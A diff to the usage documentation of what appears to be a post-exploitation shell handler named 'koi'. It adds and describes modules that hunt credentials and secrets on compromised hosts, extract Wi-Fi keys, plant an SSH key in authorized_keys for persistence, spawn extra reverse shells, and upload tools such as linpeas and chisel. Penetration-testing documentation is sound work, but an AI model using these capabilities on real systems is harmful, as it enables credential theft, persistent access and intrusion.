@@ -76,27 +76,23 @@ koi ❯ run ps 2 -a
 
 ---
 
-### `env`
+### `secrets`
 
 **Platform:** Linux, Windows PowerShell  
-**Usage:** `run env <id> [-a]`
+**Usage:** `run secrets <id>`
 
-Dumps environment variables and automatically highlights credentials, tokens, and keys based on variable name patterns (`pass`, `token`, `api`, `secret`, `aws`, ...) and value patterns (JWT, GitHub PAT, AWS keys, DB connection strings, ...).
-
-| Flag | Description |
-|---|---|
-| `-a`, `--all` | Show all variables, not just sensitive ones |
+Hunts for credentials, API keys, tokens, and sensitive data on the target. On Linux it checks shell history, SSH keys, cloud configs, database configs, .env files, git credentials, and application secrets. On Windows it checks credential manager, registry, browser data, cloud configs, and common secret stores.
 
 ```
-koi ❯ run env 1
-koi ❯ run env 2 -a
+koi ❯ run secrets 1
+koi ❯ run secrets 2
 ```
 
 ---
 
 ### `netscan`
 
-**Platform:** Linux  
+**Platform:** Linux, Windows PowerShell  
 **Usage:** `run netscan <id> [--no-scan] [-s CIDR] [-t N]`
 
 Enumerates network interfaces, routing table, ARP neighbors, listening ports, established connections, and DNS configuration. Optionally performs a ping sweep on each detected subnet to discover live hosts.
@@ -120,7 +116,7 @@ koi ❯ run netscan 1 -s 172.16.10.0/24 -t 2
 
 ### `wifi`
 
-**Platform:** Linux  
+**Platform:** Linux, Windows PowerShell  
 **Usage:** `run wifi <id>`
 
 Enumerates nearby Wi-Fi networks via `nmcli` and extracts PSK credentials from `/etc/wpa_supplicant/wpa_supplicant.conf` if readable.
@@ -281,4 +277,72 @@ Downloads and uploads a collection of common exploitation tools to the target: R
 ```
 koi ❯ run armory 2
 koi ❯ run armory 2 -o "C:\Temp\tools"
+```
+
+---
+
+## Persistence
+
+### `sshpersist`
+
+**Platform:** Linux  
+**Usage:** `run sshpersist <id> [-u USER] [-k PATH] [-t TAG] [-p PORT] [-r] [-n]`
+
+Generates an SSH keypair, installs the public key in the target's `authorized_keys`, and verifies that passwordless login works. If `-k` is given, uses an existing key instead of generating one. The private key is saved locally under `~/.koi/keys/`.
+
+| Flag | Description |
+|---|---|
+| `-u USER`, `--user USER` | Target user (default: the user owning the session) |
+| `-k PATH`, `--key PATH` | Use an existing local private key instead of generating one |
+| `-t TAG`, `--tag TAG` | Comment embedded in the key (default: `koi-<id>`) |
+| `-p PORT`, `--port PORT` | SSH port for the verification step (default: 22) |
+| `-r`, `--remove` | Revoke: remove the matching key from `authorized_keys` |
+| `-n`, `--no-verify` | Skip the non-interactive SSH check after installing |
+
+```
+koi ❯ run sshpersist 1
+koi ❯ run sshpersist 1 -u www-data
+koi ❯ run sshpersist 1 -r -t koi-1
+```
+
+---
+
+## Session
+
+### `duplicate`
+
+**Platform:** Linux, Windows PowerShell  
+**Usage:** `run duplicate <id> [-i IFACE|IP] [-p PORT]`
+
+Spawns a new reverse shell from the target back to the listener. Useful to get a second session on the same box, or to redirect the callback to another listener by passing an explicit IP.
+
+| Flag | Description |
+|---|---|
+| `-i IFACE\|IP`, `--iface IFACE\|IP` | Interface name or IP to call back to |
+| `-p PORT`, `--port PORT` | Listener port (default: the port this session connected to) |
+
+```
+koi ❯ run duplicate 1
+koi ❯ run duplicate 1 -i tun0 -p 9001
+```
+
+---
+
+## File Transfer (alternative)
+
+### `upload64`
+
+**Platform:** Linux, Windows PowerShell, Windows CMD  
+**Usage:** `run upload64 <id> <local_path> [-o REMOTE_PATH] [-c CHUNK_SIZE]`
+
+Uploads a file by encoding it as base64 and writing it in chunks through the shell. No side-channel TCP connection needed. Slower than `upload` but works on restricted targets where only the shell is reachable.
+
+| Flag | Description |
+|---|---|
+| `-o PATH`, `--output PATH` | Remote destination path |
+| `-c N`, `--chunk-size N` | Base64 bytes per command (default: 4096) |
+
+```
+koi ❯ run upload64 1 ./linpeas.sh
+koi ❯ run upload64 2 ./chisel.exe -o "C:\Temp\chisel.exe"
 ```
